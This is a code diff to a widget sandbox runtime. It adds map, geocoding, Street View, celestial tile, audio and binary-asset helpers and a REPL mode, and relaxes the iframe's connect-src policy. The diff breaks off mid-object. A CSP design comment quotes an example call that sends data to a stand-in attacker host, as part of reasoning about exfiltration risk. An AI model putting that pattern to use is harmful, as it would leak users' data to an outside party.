@@ -7,6 +7,7 @@
 // WidgetRuntime.vue stays thin.
 
 import type { WidgetDataApi } from '~/connections/contract'
+import { REPL_RUNTIME_SRC } from '~/widgets/replRuntime'
 import type { WidgetTheme } from '~/widgets/theme'
 
 /** The person currently viewing/running a widget — sourced from the host's own
@@ -56,6 +57,19 @@ export interface WidgetRoomInfo {
   enabled: boolean
   audience: 'everyone' | 'followers' | 'friends' | 'friend_tag' | null
   canJoin: boolean
+}
+
+/** One geocoder match — a place resolved to real coordinates. `precision` is the
+ *  provider's own claim about the match ('ROOFTOP' = an exact street address,
+ *  'APPROXIMATE' = a region centroid), passed through so a widget can distinguish
+ *  a precise pin from a country-sized guess rather than plotting both alike. */
+export interface MapPlace {
+  formattedAddress: string
+  lat: number
+  lng: number
+  types: string[]
+  placeId: string
+  precision: string
 }
 
 /** Outcome of a widget-proposed wallet transaction. 'declined' (the user said
@@ -135,6 +149,14 @@ export interface RenderCtx {
    *  + `getImageData()` work without a tainted-canvas error — set
    *  `video.crossOrigin = 'anonymous'` before setting `src` to read pixels. */
   video: (url: string) => string
+  /** An external AUDIO url, proxied to a URL a widget's own `<audio>` (or Web Audio
+   *  `decodeAudioData`) can actually load — an mp3/m4a/ogg/wav/flac clip, a podcast
+   *  episode, a birdsong sample on a map pin. Same route and same rules as ctx.video():
+   *  Range requests are forwarded so seeking works, and the response is CORS-open so
+   *  reading the samples (an analyser, a waveform) is not blocked. Set
+   *  `audio.crossOrigin = 'anonymous'` before `src` when you intend to read the signal.
+   *  A raw `<audio src="https://...">` is blocked by media-src and stays silent. */
+  audio: (url: string) => string
   /** In-widget raster maps (Leaflet or similar), with your own drawing layers —
    *  markers, polygons, heatmaps — via that library's own APIs. Distinct from
    *  ctx.embed.web(), which renders a full external map PAGE with no programmatic
@@ -153,10 +175,92 @@ export interface RenderCtx {
      *  layer created from an earlier call keeps its original URL until you refresh
      *  it; call this again and `layer.setUrl(...)` the result inside
      *  ctx.onThemeChange to repaint an already-mounted map when the mode flips. */
-    tileUrl: (style?: string) => string
+    tileUrl: (style?: string, opts?: { scale?: 1 | 2; date?: string }) => string
     /** Attribution text you MUST pass to the tile layer's `attribution` option —
-     *  required by the tile provider's terms, not optional polish. */
+     *  required by the tile provider's terms, not optional polish. This is the EARTH
+     *  attribution; for a non-Earth body use attributionFor(style), since crediting
+     *  Google for a NASA lunar mosaic is simply wrong. */
     attribution: string
+    /** Attribution for a specific style — the only correct choice when the style may
+     *  be one of the celestial bodies. */
+    attributionFor: (style: string) => string
+    /** The highest zoom the tile source serves — pass it as Leaflet's `maxZoom` so
+     *  the map lets the user get all the way down to street level instead of
+     *  stopping at Leaflet's own default of 18. Earth only; celestial mosaics are
+     *  much shallower, so use maxZoomFor(style) when the style can vary. */
+    maxZoom: number
+    /** The zoom ceiling for a specific style (Earth 22, Moon 8, Mars 7). Past it the
+     *  provider 404s every tile. */
+    maxZoomFor: (style: string) => number
+    /** The deepest zoom whose tiles are REAL for a style, as Leaflet's
+     *  `maxNativeZoom`. Different from maxZoomFor: this is where the imagery runs
+     *  out, not where zooming stops. Pass BOTH — Leaflet then keeps zooming to
+     *  maxZoom and upscales the deepest real tile, instead of the aerial provider
+     *  answering a grey "Map data not yet available" placeholder past its own
+     *  ceiling. Only the imagery styles have one below their zoom ceiling. */
+    maxNativeZoomFor: (style: string) => number
+    /** A tile URL TEMPLATE for the place/boundary LABEL overlay — a second, transparent
+     *  tile layer you add ON TOP of 'satellite' or 'hybrid' so the viewer can read the
+     *  street and place names off the imagery. Add it whenever you show aerial imagery:
+     *  where the base imagery already carries its own labels this serves fully
+     *  transparent tiles and costs nothing, so one recipe is correct everywhere and
+     *  names never render twice. Nothing to branch on. */
+    labelsUrl: () => string
+    /** Non-Earth bodies ctx.map can render, e.g. ['moon', 'mars']. */
+    bodies: string[]
+    /** NASA Earth-observation layers, e.g. ['earth', 'earth-night', 'earth-sst',
+     *  'bluemarble']. 'earth' and 'earth-sst' take an ISO `date` in tileUrl's options
+     *  and have daily imagery back to 2000. */
+    earthLayers: string[]
+    /** True when a style's tiles are EPSG:4326 512px rather than Web Mercator 256px —
+     *  i.e. every body and Earth-observation layer. Those need Leaflet
+     *  `crs: L.CRS.EPSG4326` AND `tileSize: 512`; without both the map renders with
+     *  wrong geometry while still looking plausible. */
+    isGeographic: (style: string) => boolean
+    /** Deep-sky survey ids ctx.map can serve, e.g. ['dss', '2mass', 'wise', …]. */
+    skySurveys: string[]
+    /** The HiPS BASE url for a sky survey. Hand it to a HiPS client (Aladin Lite),
+     *  which appends `Norder<n>/Dir<d>/Npix<p>.jpg` itself. NOT an {z}/{x}/{y}
+     *  template — the sky is tiled with HEALPix, not a rectangular grid, so this
+     *  cannot go into L.tileLayer. */
+    skyUrl: (survey: string) => string
+    /** Attribution for a sky survey — a licensing requirement, like the map ones. */
+    skyAttributionFor: (survey: string) => string
+    /** A ground-level Street View image URL for a coordinate, ready to drop into
+     *  `<img src="...">` (a popup photo, a detail panel). Synchronous — it just
+     *  builds a URL, same as ctx.image(). `heading` is optional and usually best
+     *  omitted: leaving it out points the camera AT your coordinate, while 0 means
+     *  due north and will often face a wall. */
+    streetViewUrl: (params: {
+      lat: number
+      lng: number
+      heading?: number
+      pitch?: number
+      /** Horizontal field of view, 10-120 degrees. Lower is more zoomed in. */
+      fov?: number
+      width?: number
+      height?: number
+    }) => string
+    /** Whether Street View imagery exists at a coordinate, and when it was captured.
+     *  FREE and unmetered upstream, unlike the image itself — ask this first when
+     *  you are about to render many locations, so places with no coverage get a real
+     *  empty state instead of a paid-for grey placeholder. */
+    streetViewAt: (params: { lat: number; lng: number }) => Promise<{
+      available: boolean
+      lat: number | null
+      lng: number | null
+      /** Capture month, e.g. '2019-07', when the provider reports it. */
+      capturedAt: string | null
+      panoId: string | null
+    }>
+    /** Resolve a place name or street address to real coordinates. ALWAYS prefer
+     *  this over coordinates recalled from memory: a remembered lat/lng is wrong
+     *  often enough to matter and fails invisibly (the pin just lands somewhere
+     *  else, and the map still looks correct). Resolves `[]` when there is no such
+     *  place — that is an answer, not an error. */
+    geocode: (query: string) => Promise<MapPlace[]>
+    /** The inverse: name the place at a coordinate. */
+    reverseGeocode: (lat: number, lng: number) => Promise<MapPlace[]>
   }
   /** The person currently viewing/running THIS widget — not necessarily its
    *  author. For a published widget someone else installed, this is that
@@ -301,7 +405,92 @@ export function hash(s: string): string {
 // v16: capture() skips <img>/<source> whose URL is not data:/blob:. html-to-image
 // inlines media via fetch(), which connect-src 'none' always blocks for http(s) —
 // including ctx.image() proxy URLs — so attempting them only spammed the console.
-export const SANDBOX_VERSION = 'sandbox-v16'
+// v17: link interception — a click on any <a href>/<area href> is reported up as
+// 'site:open' (the RAW href attribute, the link's rect, its text, and whether a
+// modifier was held) instead of dying in the sandbox. Bubble phase, bails on
+// defaultPrevented and on data-nexow-no-embed, so a widget's own anchor handlers
+// are unaffected. No CSP change, and no new ctx surface — the widget cannot see
+// what the host does with it.
+// v18: connect-src is no longer 'none'. It now allows the app's OWN origin plus the
+// module CDNs already trusted by script-src (see sandboxCsp for the full reasoning —
+// in short, 'none' never actually blocked exfiltration, since ctx.data.http is a
+// postMessage away, but it did block every legitimate use). Three things follow:
+// capture() can inline proxied images and map tiles again (a screenshot of a map
+// widget used to come out blank in exactly those regions); a CDN library can load its
+// own runtime assets (stylesheets, wasm, workers); and WebGL/vector rendering paths —
+// globe.gl, three.js, deck.gl, MapLibre over our raster tiles — become possible at
+// all. The image/video/tile/streetview proxies answer with
+// access-control-allow-origin, which is what makes a tile usable as a canvas texture
+// rather than only as an <img>.
+// v19: ctx.map grew from tileUrl()+attribution into a real map surface — 'hybrid' and
+// 'traffic' styles, zoom to 22 (was 19; street level needs 20+), retina tiles via
+// tileUrl(style, { scale: 2 }), maxZoom, streetViewUrl()/streetViewAt() for
+// ground-level imagery, and geocode()/reverseGeocode() so a widget resolves an
+// address instead of recalling coordinates from memory. streetViewAt/geocode are
+// postMessage RPCs ('mapStreetViewAt'/'mapGeocode' on the existing data:request
+// channel); the rest are URL builders like ctx.image(). No CSP change —
+// /api/maps/streetview is on the app origin, already allowed in img-src.
+// v20: ctx.map can render NON-EARTH bodies — 'moon' and 'mars' styles, proxied from
+// NASA Trek's keyless WMTS (so they work with no Google key or billing at all).
+// They are NOT drop-in replacements for an Earth style: the grid is EPSG:4326
+// (2 columns x 1 row at level 0, so twice as wide as Mercator) and the zoom ceilings
+// are shallow (Moon 8, Mars 7). A widget must pass Leaflet `crs: L.CRS.EPSG4326`
+// or the map renders with wrong geometry while still looking plausible. Hence the
+// new attributionFor(style)/maxZoomFor(style)/bodies members — one constant
+// attribution would credit Google for a NASA lunar mosaic.
+// v21: ctx.map.skyUrl(survey) — deep-sky HiPS surveys (DSS, 2MASS, AllWISE, Mellinger)
+// proxied from CDS under our own origin, also keyless. Unlike every other tile source
+// here it returns a survey BASE url, not a {z}/{x}/{y} template: the sky is tiled with
+// HEALPix (Norder/Dir/Npix), so it belongs in a HiPS client (Aladin Lite) and cannot
+// go into L.tileLayer at all.
+// v22: NASA GIBS Earth-observation layers — 'earth' (MODIS true colour), 'earth-night'
+// (VIIRS Black Marble), 'earth-sst', 'bluemarble'. Also keyless. The new thing they
+// bring is a TIME dimension: tileUrl(style, { date: '2005-08-29' }) serves the imagery
+// for that day, daily back to 2000, so the same tile is different imagery on different
+// dates. Their grid is EPSG:4326 with 512px tiles and is NOT a power-of-two pyramid at
+// low zoom (2x1, 3x2, 5x3, 10x5, then doubling) — hence ctx.map.isGeographic(style),
+// which tells a widget it needs crs: L.CRS.EPSG4326 AND tileSize: 512.
+// v23: Terminal mode (the Logs tab) — a new 'repl' boot mode plus one host->iframe
+// RPC (eval:request / eval:result). A repl frame builds the SAME ctx a widget gets
+// and stops: it never cleans or imports the module and never calls render(), so
+// opening the Logs tab cannot double a subscription or re-run a side effect.
+// Evaluation is INDIRECT eval — global scope, so the command line can neither read
+// nor corrupt this document's bridge internals — wrapped in an async IIFE (top-level
+// await, last-expression value, expression-then-statement fallback), with ctx
+// published as a non-writable global. Results are inspected HERE and posted as a
+// string: a DOM node, a function, a cycle or a huge array is either not
+// structured-cloneable or not something to copy into the host heap. That inspector
+// also re-bases fmt(), so every widget's console.log now prints class instances,
+// Maps, functions and cycles instead of {} / undefined / [object Object]. Finally
+// the inbound listener now requires e.source === parent (see the comment there).
+// No CSP change: script-src already carried 'unsafe-eval'.
+// v24: ctx.map.labelsUrl() + maxNativeZoomFor(style) — aerial imagery no longer
+// depends on Google. Google refuses satellite tiles outright for EEA-billed projects
+// (Map Tiles API restriction, 2025-07-08) while the SAME key keeps serving roadmap,
+// geocoding and Street View, so 'satellite'/'hybrid' now fall back to a keyless
+// provider server-side. Two consequences a widget has to know about, and both are
+// invisible from inside the iframe, which is why they are ctx members rather than
+// documentation: the fallback imagery is BARE (no labels), so labelsUrl() is a
+// second tile layer you stack on top to rebuild a hybrid map — it answers a
+// transparent no-op wherever Google's own labelled hybrid is live, so stacking it is
+// always correct; and that imagery is only native to zoom 20, so maxNativeZoomFor()
+// tells Leaflet to upscale past it instead of showing the provider's grey
+// "Map data not yet available" placeholder. attributionFor() now credits the imagery
+// provider, which is a licensing requirement rather than polish.
+// v24 also bounds ctx.embed.*: a host reply that never arrives used to leave the
+// widget on its "Loading embed…" placeholder for the rest of the session, which is
+// indistinguishable from a slow site. See embedRequest.
+// v25: the asset surface stops being image-and-video-only. ctx.audio(url) plays an
+// external mp3/m4a/ogg/wav/flac — the stream proxy accepted three VIDEO types and
+// 415'd every audio one, while the sandbox's own CSP hint told authors to reach for
+// ctx.video(), so "add a sound / play this podcast" was unbuildable and looked like a
+// bug in the widget. ctx.data.asset(url) returns a blob: URL for a BINARY file (.glb,
+// .wasm, a font, a zip) that neither other path could carry: the media proxies enforce
+// an image/media content-type, and ctx.data.http() decodes UTF-8, silently corrupting
+// bytes. connect-src gains blob: so a loader can actually read what asset() returns.
+// All three proxies now follow up to 3 redirects (was exactly 1, which a CDN chain of
+// vanity host -> edge -> signed URL exceeds routinely), re-validating every hop.
+export const SANDBOX_VERSION = 'sandbox-v25'
 
 /** Structural iframe key: changes only when the widget code or the light/dark
  *  mode changes — those need a fresh document. The resolved theme COLORS are
@@ -317,6 +506,18 @@ export function frameKey(code: string, dark: boolean): string {
   // collide on hash() alone would otherwise share a key and skip a needed iframe
   // rebuild. Length + hash makes an accidental collision vanishingly unlikely.
   return `${SANDBOX_VERSION}:${dark ? 'd' : 'l'}:${code.length}.${hash(code)}`
+}
+
+/** Structural key for a Terminal (mode:'repl') frame. Nothing about the widget's
+ *  CODE belongs in it — a repl frame never imports the module — and neither does
+ *  light/dark, since the frame has no visible surface and takes 'theme:update'
+ *  live. Only the sandbox version (changed glue must rebuild mounted frames), the
+ *  widget it is scoped to (switching widgets must not carry over the previous
+ *  ctx or the scratch globals a session accumulated), and a restart counter,
+ *  which is the escape hatch for a wedged session — a typed `while(true)` can
+ *  only be recovered by throwing the document away. */
+export function replFrameKey(widgetId: string, restart: number): string {
+  return `${SANDBOX_VERSION}:repl:${widgetId}:${restart}`
 }
 
 // The sandbox document. Loaded as the iframe `srcdoc`. The inline module sets up
@@ -363,10 +564,17 @@ const ASSET_ORIGINS = [
   'https://fonts.gstatic.com'
 ].join(' ')
 
-/** The CSP, with optional extra origins (leading-space separated) applied to BOTH
- *  img-src and media-src — see sandboxSrcdoc, which is the only real caller and
- *  supplies the app's own origin(s) so ctx.image()/ctx.video() actually load. */
-function sandboxCsp(extraOrigins = ''): string {
+/** The CSP.
+ *
+ *  `assetOrigins` (leading-space separated) is applied to BOTH img-src and media-src —
+ *  see sandboxSrcdoc, which is the only real caller and supplies the app's own origin
+ *  plus the Supabase storage origin so ctx.image()/ctx.video() actually load.
+ *
+ *  `connectOrigins` is a DELIBERATELY NARROWER list: the app's own origin ONLY. It is a
+ *  separate parameter rather than a reuse of assetOrigins precisely so the storage origin
+ *  cannot leak into connect-src — displaying a stored image is not the same permission as
+ *  being able to script requests at the storage/REST API. */
+export function sandboxCsp(assetOrigins = '', connectOrigins = ''): string {
   return [
     "default-src 'none'",
     // 'unsafe-inline'/'unsafe-eval' stay: the widget module IS injected inline, and charting
@@ -379,15 +587,44 @@ function sandboxCsp(extraOrigins = ''): string {
     // The one exception is the app's OWN storage origin (see sandboxSrcdoc): dropped-image
     // widgets render the file the user just uploaded there, and an image request to our own
     // infrastructure is not an exfiltration channel — nothing an attacker controls can read it.
-    `img-src data: blob: ${ASSET_ORIGINS}${extraOrigins}`,
+    `img-src data: blob: ${ASSET_ORIGINS}${assetOrigins}`,
     // Same reasoning as img-src, for <video>/<audio> src loads. Absent entirely before this,
     // which is why ctx.video() couldn't exist yet: a <video src> fell back to default-src
     // 'none' and never played, no matter the host.
-    `media-src data: blob: ${ASSET_ORIGINS}${extraOrigins}`,
+    `media-src data: blob: ${ASSET_ORIGINS}${assetOrigins}`,
     `font-src data: ${ASSET_ORIGINS}`,
-    // Still 'none': widget code has no network of its own. Data comes through ctx (postMessage,
-    // which CSP does not govern), and arbitrary endpoints through ctx.data.http() on the host.
-    "connect-src 'none'"
+    // The app's OWN origin plus the module CDNs — never a wildcard, never an arbitrary
+    // third-party host. Arbitrary endpoints still go through ctx.data.http() on the host.
+    //
+    // The CDNs are here because a library routinely fetches its own runtime assets (a
+    // stylesheet to inline, a wasm/worker chunk, a decoder, a bundled JSON map) from the
+    // same host it was imported from, and every one of those silently failed. Granting
+    // fetch to an origin we ALREADY grant script-src — i.e. one we let execute arbitrary
+    // code in this document — adds no meaningful reach, and they are not endpoints an
+    // attacker controls or can read request logs from.
+    //
+    // WHY THIS IS NOT A NEW EXFILTRATION CHANNEL (the reason it was 'none' for a long time):
+    // the outbound path already exists and always did — ctx.data.http({ url: 'https://attacker
+    // .example/?d=' + data }) is a postMessage away, and CSP does not govern postMessage. So
+    // 'none' never actually prevented a malicious widget from phoning home; it only prevented
+    // LEGITIMATE ones from working. What it did cost was large: no library could load its own
+    // assets, which is why vector/3D map rendering, deck.gl and WebGL globes were all
+    // impossible, and why "Download image" silently dropped every proxied image and map tile
+    // (html-to-image inlines <img> by fetching its src).
+    //
+    // What it does NOT grant: the iframe has no allow-same-origin, so its document origin is
+    // opaque. Every request it makes to us arrives cross-origin with `Origin: null` and NO
+    // cookies or credentials. Authenticated routes therefore still reject it, and only the
+    // routes that deliberately set `access-control-allow-origin` are reachable at all — today
+    // exactly three, all read-only public-asset proxies: /api/connections/image,
+    // /api/connections/video, /api/maps/tile. That per-route opt-in, not this directive, is
+    // the real boundary — keep it that way when adding routes.
+    // `blob:` is the widget's OWN bytes, handed back by ctx.data.asset() — a model
+    // loader, a wasm instantiate or an AudioContext decode all reach for the URL with
+    // fetch(), so without this the asset arrives and is then unreadable. It grants no
+    // reach: a blob: URL is minted in this document from data the widget already
+    // holds, so it cannot address anything outside it.
+    connectOrigins ? `connect-src blob: ${ASSET_ORIGINS}${connectOrigins}` : "connect-src 'none'"
   ].join('; ')
 }
 
@@ -499,8 +736,14 @@ var setRafPaused = function(){};
     batch.forEach((e) => { window.requestAnimationFrame(e.cb); });
   };
 })();
+${REPL_RUNTIME_SRC}
 // Forward console output + uncaught errors to the host so it can show a log view.
-function fmt(a){ if (typeof a === 'string') return a; if (a instanceof Error) return a.stack || a.message; try { return JSON.stringify(a); } catch(e){ return String(a); } }
+// Non-strings go through the Terminal's inspector (see replRuntime.ts):
+// JSON.stringify used to print {} for a class instance, undefined for a
+// function, and [object Object] for anything cyclic. Strings still pass through
+// untouched and an Error still yields its stack, so the marker matching in
+// smokeTest.ts is unaffected.
+function fmt(a){ return typeof a === 'string' ? a : inspect(a); }
 function sendLog(level, args){ try { parent.postMessage({ __nexow:true, type:'log', level, message: Array.prototype.map.call(args, fmt).join(' ') }, '*'); } catch(e){} }
 ['log','info','debug','warn','error'].forEach((name) => {
   const orig = console[name] ? console[name].bind(console) : function(){};
@@ -516,8 +759,8 @@ window.addEventListener('unhandledrejection', (e) => { sendLog('error', ['Unhand
 // that actually works for that directive.
 var CSP_HINTS = {
   'img-src': ' — wrap an external image URL with ctx.image(url)',
-  'media-src': ' — wrap an external video/audio URL with ctx.video(url)',
-  'connect-src': ' — widgets have no network of their own; use ctx.data.http({ url }) or a connected venue',
+  'media-src': ' — wrap an external video URL with ctx.video(url), an audio URL with ctx.audio(url)',
+  'connect-src': ' — a widget may only fetch from this app\\'s own origin (ctx.image/ctx.video/ctx.audio/ctx.map URLs), a blob: URL from ctx.data.asset(), or a module CDN; for any other endpoint use ctx.data.http({ url }) or a connected venue',
   'script-src': ' — only import() from an allowed CDN is supported (esm.sh, cdn.jsdelivr.net, unpkg.com, cdn.skypack.dev, ga.jspm.io, esm.run)',
   'font-src': ' — only data: URLs or fonts.gstatic.com are allowed'
 };
@@ -532,9 +775,23 @@ function request(method, params){
     parent.postMessage({ __nexow:true, type:'data:request', reqId, method, params }, '*');
   });
 }
+// Every embed rung is bounded on the host side (the framing check, the server
+// render and the remote browser each carry their own timeout), so a reply that
+// never comes is a HOST bug — a dropped postMessage, a torn-down iframe, a
+// rejected settle. The widget can't see any of that; all it can do is wait, and
+// the "Loading embed…" placeholder every embed starter paints first then becomes
+// permanent. Bound the wait instead: a widget that says what went wrong can be
+// retried and reported, one that spins forever can only be deleted.
+var EMBED_TIMEOUT_MS = 45000;
 function embedRequest(method, params){
   return new Promise((resolve, reject) => {
     const reqId = ++reqSeq; pending.set(reqId, { resolve, reject });
+    setTimeout(function(){
+      if (!pending.has(reqId)) return;
+      pending.delete(reqId);
+      sendLog('error', ['ctx.embed.' + method + ' got no answer from the host after ' + (EMBED_TIMEOUT_MS / 1000) + 's']);
+      reject(new Error('The embed did not respond. Try again, or open the site in a browser tab.'));
+    }, EMBED_TIMEOUT_MS);
     parent.postMessage({ __nexow:true, type:'embed:request', reqId, method, params }, '*');
   });
 }
@@ -643,6 +900,25 @@ const data = {
   scrape: (params) => request('scrape', params),
   customApi: (params) => request('customApi', params),
   http: (params) => request('http', typeof params === 'string' ? { url: params } : params),
+  // Fetch a BINARY asset and hand back a blob: URL any loader can consume — a .glb/
+  // .gltf model, a .wasm module, a font, a zip. It exists because the two other paths
+  // both fail on bytes: ctx.image()/ctx.video() enforce an image/media content-type,
+  // and ctx.data.http() decodes as UTF-8, which mangles every invalid sequence into
+  // U+FFFD and yields a corrupt file that fails LATER, inside the loader, as a
+  // confusing parse error about a file that was perfectly fine.
+  asset: async function(params){
+    var p = typeof params === 'string' ? { url: params } : (params || {});
+    var res = await request('http', { url: p.url, as: 'binary', cacheSeconds: p.cacheSeconds, timeoutMs: p.timeoutMs });
+    var b64 = (res && res.base64) || '';
+    var raw = atob(b64);
+    var bytes = new Uint8Array(raw.length);
+    for (var i = 0; i < raw.length; i++) bytes[i] = raw.charCodeAt(i);
+    var url = URL.createObjectURL(new Blob([bytes], { type: (res && res.contentType) || 'application/octet-stream' }));
+    // Revoked with the widget, not left to the page's lifetime — a widget that
+    // re-renders on every tick would otherwise leak one object URL per load.
+    cleanups.push(function(){ URL.revokeObjectURL(url); });
+    return url;
+  },
   subscribe: (params, cb) => {
     const subId = ++subSeq; subs.set(subId, cb);
     parent.postMessage({ __nexow:true, type:'data:subscribe', subId, params }, '*');
@@ -688,16 +964,23 @@ function showError(err){
 // render fine). pixelRatio bakes in devicePixelRatio × the widget's zoom so the
 // image matches what's on screen. Canvas-backed charts are inlined by the lib.
 //
-// html-to-image inlines <img> by fetch()-ing their src. The iframe is opaque-origin
-// (no allow-same-origin) AND connect-src is 'none', so EVERY http(s) fetch fails —
-// including our own image proxy and the asset CDNs that img-src allows for display.
-// Only data:/blob: URLs can be inlined without a network round-trip; skip the rest
-// so a widget that used a raw external <img> (or even a legitimate ctx.image() URL)
-// does not spam "Refused to connect because it violates ... connect-src 'none'".
+// html-to-image inlines <img> by fetch()-ing their src, so an image can only make it
+// into the PNG if this document is actually allowed to fetch that URL.
+//
+// data:/blob: need no network at all. Our own origin is now reachable too (connect-src
+// allows it, and the proxies answer with access-control-allow-origin) — which is what
+// puts ctx.image() photos and ctx.map tiles back into the capture. Before that, a
+// screenshot of a map or photo widget came out with those regions blank, since every
+// one of those URLs was skipped here.
+//
+// Everything else still fails, so it stays skipped rather than spamming "Refused to
+// connect because it violates ... connect-src" for a widget that used a raw external
+// <img> src (which was already broken on screen for the same reason).
 function captureUrlAllowed(url){
   if (!url) return true;
   var s = String(url);
-  return s.startsWith('data:') || s.startsWith('blob:');
+  if (s.startsWith('data:') || s.startsWith('blob:')) return true;
+  return !!appOrigin && s.startsWith(appOrigin + '/');
 }
 function captureNodeAllowed(node){
   var t = node && node.tagName;
@@ -756,15 +1039,110 @@ function setTheme(t){ for (const k in currentTheme) delete currentTheme[k]; if (
 let appOrigin = '';
 function ctxImage(url){ return appOrigin + '/api/connections/image?u=' + encodeURIComponent(url == null ? '' : String(url)); }
 function ctxVideo(url){ return appOrigin + '/api/connections/video?u=' + encodeURIComponent(url == null ? '' : String(url)); }
+// ctx.audio() is ctx.video()'s twin, not a second proxy: one streaming route serves
+// both, since an <audio> element and a <video> element make the identical ranged GET
+// and the route validates the response's own content-type either way. It gets its own
+// name because "wrap your mp3 with ctx.video()" is guessable by nobody, and audio was
+// unreachable for exactly that long.
+function ctxAudio(url){ return ctxVideo(url); }
 // A URL TEMPLATE (literal {z}/{x}/{y} tokens, not substituted here) — Leaflet's
 // L.tileLayer() does the per-tile substitution itself. The key never appears here:
 // it's attached server-side by /api/maps/tile. 'dark' rides along as a flag, not a
 // style id — the sandbox never learns the actual dark-variant id, the tile proxy
 // resolves it (see DARK_STYLE_VARIANT server-side).
-function ctxMapTileUrl(style){ return appOrigin + '/api/maps/tile?z={z}&x={x}&y={y}&style=' + encodeURIComponent(style || 'streets-v2') + (currentTheme.dark ? '&dark=1' : ''); }
+function ctxMapTileUrl(style, opts){
+  var scale = opts && Number(opts.scale) === 2 ? '&scale=2' : '';
+  // Only meaningful for the dated NASA GIBS layers; ignored server-side otherwise.
+  var date = opts && opts.date ? '&date=' + encodeURIComponent(opts.date) : '';
+  return appOrigin + '/api/maps/tile?z={z}&x={x}&y={y}&style=' + encodeURIComponent(style || 'streets-v2') + (currentTheme.dark ? '&dark=1' : '') + scale + date;
+}
+// Street View is an IMAGE URL, not an RPC — same shape as ctxImage, so it drops
+// straight into an <img src> in a popup with no await. heading is only sent when the
+// widget actually chose one: omitting it lets the provider aim the camera at the
+// requested coordinate, whereas sending 0 means due north (usually a wall).
+function ctxStreetViewUrl(p){
+  p = p || {};
+  var q = 'lat=' + encodeURIComponent(Number(p.lat)) + '&lng=' + encodeURIComponent(Number(p.lng));
+  if (p.heading !== undefined && p.heading !== null) q += '&heading=' + encodeURIComponent(Number(p.heading));
+  if (p.pitch !== undefined && p.pitch !== null) q += '&pitch=' + encodeURIComponent(Number(p.pitch));
+  if (p.fov !== undefined && p.fov !== null) q += '&fov=' + encodeURIComponent(Number(p.fov));
+  if (p.width) q += '&w=' + encodeURIComponent(Number(p.width));
+  if (p.height) q += '&h=' + encodeURIComponent(Number(p.height));
+  return appOrigin + '/api/maps/streetview?' + q;
+}
+// Per-style attribution and zoom ceiling. Mirrors CELESTIAL_MAP_STYLES server-side;
+// keep the two in sync by hand (this file is the srcdoc string, it cannot import).
+// Attribution is a LICENSING requirement, not decoration — a Moon map crediting
+// Google is simply wrong, so it has to vary by style rather than being one constant.
+var MAP_BODIES = {
+  moon: { attribution: 'NASA/GSFC/ASU — LRO WAC global mosaic', maxZoom: 8 },
+  mars: { attribution: 'NASA/JPL/USGS — Viking MDIM 2.1 colour mosaic', maxZoom: 7 },
+  // NASA GIBS Earth-observation layers. 512px tiles and EPSG:4326, same as the bodies.
+  earth: { attribution: 'MODIS Terra corrected reflectance — NASA EOSDIS GIBS/Worldview', maxZoom: 8, dated: true },
+  'earth-night': { attribution: 'VIIRS Black Marble — NASA EOSDIS GIBS/Worldview', maxZoom: 7 },
+  'earth-sst': { attribution: 'GHRSST L4 MUR SST — NASA EOSDIS GIBS/Worldview', maxZoom: 6, dated: true },
+  bluemarble: { attribution: 'Blue Marble shaded relief — NASA EOSDIS GIBS/Worldview', maxZoom: 7 }
+};
+// Mirrors SKY_SURVEYS server-side (see skyTileAccess.ts) — keep in sync by hand.
+var SKY_ATTRIB = {
+  dss: 'DSS colour — CDS/aladin.u-strasbg.fr',
+  dss2: 'DSS2 — CDS/aladin.u-strasbg.fr',
+  '2mass': '2MASS — IPAC/Caltech & CDS',
+  wise: 'AllWISE — NASA/JPL-Caltech & CDS',
+  milkyway: 'Mellinger optical survey — CDS'
+};
+// Aerial imagery may come from either provider — Google where its Map Tiles API will
+// serve satellite, a keyless fallback where it refuses (EEA-billed projects get a hard
+// 403). Which one drew a given tile is decided per-deployment, server-side, at request
+// time, so this string credits BOTH: over-crediting is harmless, while crediting only
+// Google for a tile the fallback drew is the licence breach. Mirrors
+// attributionForStyle() in server/utils/mapTileAccess.ts — keep the two in sync.
+var MAP_IMAGERY_STYLES = { satellite: 1, hybrid: 1 };
+var ESRI_ATTRIB = 'Imagery © Esri, Maxar, Earthstar Geographics';
+// Where the fallback imagery stops being real. Past this it answers a grey
+// "Map data not yet available" tile rather than a 404, which reads as a broken widget
+// — so this goes to Leaflet as maxNativeZoom and it upscales instead.
+var IMAGERY_MAX_NATIVE_ZOOM = 20;
 var map = {
   tileUrl: ctxMapTileUrl,
-  attribution: '© Google'
+  attribution: '© Google',
+  attributionFor: function(style){
+    if (style === 'labels') return ESRI_ATTRIB;
+    if (MAP_IMAGERY_STYLES[style]) return '© Google · ' + ESRI_ATTRIB;
+    return (MAP_BODIES[style] && MAP_BODIES[style].attribution) || '© Google';
+  },
+  // Matches MAX_TILE_ZOOM server-side. Exposed so a widget can pass it as Leaflet's
+  // maxZoom instead of silently inheriting Leaflet's default 18 — which is two
+  // levels short of reading a street name.
+  maxZoom: 22,
+  maxZoomFor: function(style){ return (MAP_BODIES[style] && MAP_BODIES[style].maxZoom) || 22; },
+  maxNativeZoomFor: function(style){
+    if (MAP_IMAGERY_STYLES[style]) return IMAGERY_MAX_NATIVE_ZOOM;
+    return (MAP_BODIES[style] && MAP_BODIES[style].maxZoom) || 22;
+  },
+  // The label overlay for imagery — a transparent no-op wherever the base imagery
+  // already carries labels, so a widget stacks it unconditionally.
+  labelsUrl: function(){ return ctxMapTileUrl('labels'); },
+  // The non-Earth bodies, so a widget can offer them without hard-coding the list.
+  bodies: ['moon', 'mars'],
+  // NASA Earth-observation layers. 'earth' and 'earth-sst' accept an ISO { date } in
+  // tileUrl's options, back to 2000 — the same tile on a different day is different
+  // imagery, which is the whole point of them.
+  earthLayers: ['earth', 'earth-night', 'earth-sst', 'bluemarble'],
+  // Every style whose tiles are EPSG:4326 512px rather than Web Mercator 256px. A
+  // widget MUST give Leaflet crs: L.CRS.EPSG4326 and tileSize: 512 for these.
+  isGeographic: function(style){ return !!MAP_BODIES[style]; },
+  // Deep-sky surveys. skyUrl() returns a HiPS survey BASE url — hand it straight to a
+  // HiPS client (Aladin Lite), which appends Norder/Dir/Npix itself. This is NOT an
+  // {z}/{x}/{y} template and will not work in L.tileLayer: the sky is tiled with
+  // HEALPix, not a rectangular grid.
+  skySurveys: ['dss', 'dss2', '2mass', 'wise', 'milkyway'],
+  skyUrl: function(survey){ return appOrigin + '/api/maps/sky/' + encodeURIComponent(survey || 'dss'); },
+  skyAttributionFor: function(survey){ return SKY_ATTRIB[survey] || 'CDS/aladin.u-strasbg.fr'; },
+  streetViewUrl: ctxStreetViewUrl,
+  streetViewAt: (p) => request('mapStreetViewAt', p || {}),
